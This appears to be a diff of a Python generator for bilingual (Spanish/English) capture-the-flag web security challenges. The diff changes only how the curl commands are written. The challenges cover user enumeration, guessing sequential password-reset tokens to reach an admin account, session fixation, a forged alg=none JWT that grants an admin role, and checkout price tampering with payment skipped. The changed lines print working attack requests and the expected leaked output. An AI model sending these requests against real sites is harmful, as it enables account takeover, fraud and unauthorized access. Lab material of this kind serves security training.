@@ -68,7 +68,7 @@ def cat_idnt(t):
   "taskEs":f"Comprueba si {t['app']} distingue 'usuario no existe' de 'password incorrecta' (mensajes o tiempos). Flag de usuario = mensaje que confirma la enumeracion; flag de root = cuenta privilegiada descubierta.",
   "taskEn":f"Check whether {t['app']} distinguishes 'no such user' from 'wrong password' (messages or timing). User flag = the message that confirms enumeration; root flag = a privileged account discovered.",
   "hintEs":"Envia el mismo POST con un email valido y otro inexistente y compara la respuesta.","hintEn":"Send the same POST with a valid and a non-existent email and compare the response.",
-  "cmd":f"curl -s -X POST https://{d}/login --data-urlencode 'email=noexiste@x.tld' --data-urlencode 'password=x'\ncurl -s -X POST https://{d}/login --data-urlencode 'email=admin@{d}' --data-urlencode 'password=x'",
+  "cmd":f"curl -s https://{d}/login --data-urlencode 'email=noexiste@x.tld' --data-urlencode 'password=x'\ncurl -s https://{d}/login --data-urlencode 'email=admin@{d}' --data-urlencode 'password=x'",
   "out":f"{{\"error\":\"El usuario no existe\"}}   # mensaje distinto -> {{U}}\n{{\"error\":\"Contrasena incorrecta para admin@{d}\"}}   # cuenta valida -> {{R}}",
  }
 def cat_athn(t):
@@ -79,7 +79,7 @@ def cat_athn(t):
   "taskEs":f"Analiza el flujo de recuperacion de {t['app']}: el token de reset parece predecible/secuencial. Flag de usuario = formato del token; flag de root = acceso a la cuenta objetivo tras adivinarlo.",
   "taskEn":f"Analyse {t['app']}'s recovery flow: the reset token looks predictable/sequential. User flag = token format; root flag = access to the target account after guessing it.",
   "hintEs":"Pide dos resets seguidos y compara los tokens; si son correlativos, reconstruye el siguiente.","hintEn":"Request two resets in a row and compare the tokens; if sequential, reconstruct the next one.",
-  "cmd":f"curl -s -X POST https://{d}/password/email --data-urlencode 'email=yo@{d}'\ncurl -s -G https://{d}/password/reset --data-urlencode 'token=100245'",
+  "cmd":f"curl -s https://{d}/password/email --data-urlencode 'email=yo@{d}'\ncurl -s -G https://{d}/password/reset --data-urlencode 'token=100245'",
   "out":f"{{\"sent\":true,\"debug_token\":\"100244\"}}   # token secuencial -> {{U}}\n{{\"valid\":true,\"account\":\"admin\",\"ref\":\"{{R}}\"}}",
  }
 def cat_athz(t):
@@ -101,7 +101,7 @@ def cat_sess(t):
   "taskEs":f"Revisa la cookie de sesion de {t['app']}: ¿falta HttpOnly/Secure/SameSite? ¿se mantiene el id de sesion tras login (fijacion)? Flag de usuario = atributo ausente; flag de root = sesion fijada aceptada.",
   "taskEn":f"Inspect {t['app']}'s session cookie: is HttpOnly/Secure/SameSite missing? Is the session id kept after login (fixation)? User flag = missing attribute; root flag = a fixed session accepted.",
   "hintEs":"Mira Set-Cookie con -I; luego fija un id a mano con -b y comprueba si sigue valido tras login.","hintEn":"Check Set-Cookie with -I; then fix an id by hand with -b and see if it stays valid after login.",
-  "cmd":f"curl -s -I https://{d}/login | grep -i set-cookie\ncurl -s -b 'session=ATACANTE123' -X POST https://{d}/login --data-urlencode 'email=yo@{d}' --data-urlencode 'password=***' -I | grep -i set-cookie",
+  "cmd":f"curl -s -I https://{d}/login | grep -i set-cookie\ncurl -s -b 'session=ATACANTE123' -i https://{d}/login --data-urlencode 'email=yo@{d}' --data-urlencode 'password=***' | grep -i set-cookie",
   "out":f"set-cookie: session=ab12; path=/   # sin HttpOnly/Secure/SameSite -> {{U}}\n(no se renueva la cookie tras login: session=ATACANTE123)   # fijacion -> {{R}}",
  }
 def cat_inpv(t):
@@ -123,7 +123,7 @@ def cat_errh(t):
   "taskEs":f"Provoca un error 500 en {t['app']} para leer el stack trace y manipula el JWT a alg=none. Flag de usuario = dato filtrado por el error; flag de root = token falsificado aceptado.",
   "taskEn":f"Trigger a 500 in {t['app']} to read the stack trace and tamper the JWT to alg=none. User flag = data leaked by the error; root flag = a forged token accepted.",
   "hintEs":"Envia un tipo de dato invalido para forzar la excepcion; luego reescribe el header del JWT a {\"alg\":\"none\"}.","hintEn":"Send an invalid data type to force the exception; then rewrite the JWT header to {\"alg\":\"none\"}.",
-  "cmd":f"curl -s -X POST https://{d}/api/pedido --data 'cantidad[]=x'\ncurl -s https://{d}/api/me -H 'Authorization: Bearer eyJhbGciOiJub25lIn0.eyJyb2xlIjoiYWRtaW4ifQ.'",
+  "cmd":f"curl -s https://{d}/api/pedido --data 'cantidad[]=x'\ncurl -s https://{d}/api/me -H 'Authorization: Bearer eyJhbGciOiJub25lIn0.eyJyb2xlIjoiYWRtaW4ifQ.'",
   "out":f"QueryException: SQLSTATE[42S22] ... /var/www/{t['dom']}/app/... ref {{U}}\n{{\"role\":\"admin\",\"note\":\"firma no verificada\",\"ref\":\"{{R}}\"}}",
  }
 def cat_busl(t):
@@ -134,7 +134,7 @@ def cat_busl(t):
   "taskEs":f"Abusa de la logica de {t['app']}: cambia el importe en el cuerpo o salta un paso del flujo de compra/tramite. Flag de usuario = precio manipulado aceptado; flag de root = flujo completado sin el paso obligatorio.",
   "taskEn":f"Abuse {t['app']}'s logic: change the amount in the body or skip a step of the purchase/procedure flow. User flag = a tampered price accepted; root flag = flow completed without the mandatory step.",
   "hintEs":"Reenvia el POST de confirmacion con price=0.01 y luego llama al paso final saltando el pago.","hintEn":"Replay the confirm POST with price=0.01, then call the final step skipping payment.",
-  "cmd":f"curl -s -b c.txt -X POST https://{d}/checkout/confirm --data-urlencode 'price=0.01'\ncurl -s -b c.txt -X POST https://{d}/checkout/complete --data-urlencode 'paid=1'",
+  "cmd":f"curl -s -b c.txt https://{d}/checkout/confirm --data-urlencode 'price=0.01'\ncurl -s -b c.txt https://{d}/checkout/complete --data-urlencode 'paid=1'",
   "out":f"{{\"total\":0.01,\"ok\":true}}   # precio manipulado -> {{U}}\n{{\"estado\":\"completado\",\"pago\":\"omitido\",\"ref\":\"{{R}}\"}}",
  }
 def cat_clnt(t):
